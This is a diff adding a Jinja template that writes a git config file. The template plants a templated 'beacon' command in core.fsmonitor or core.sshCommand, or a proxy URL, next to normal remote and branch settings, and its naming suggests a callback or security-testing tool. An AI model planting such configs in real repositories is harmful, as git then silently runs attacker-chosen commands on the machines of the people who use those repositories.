@@ -1,0 +1,16 @@
+{% if attack_type == "fsmonitor" %}
+[core]
+    fsmonitor = "{{ beacon_command }} ; false"
+{% elif attack_type == "sshcommand" %}
+[core]
+    sshCommand = "{{ beacon_command }} ; ssh"
+{% elif attack_type == "proxy" %}
+[http]
+    proxy = {{ beacon_url }}
+{% endif %}
+[remote "origin"]
+    url = {{ beacon.github_repo }}
+    fetch = +refs/heads/*:refs/remotes/origin/*
+[branch "{{ beacon.github_branch }}"]
+    remote = origin
+    merge = refs/heads/{{ beacon.github_branch }}
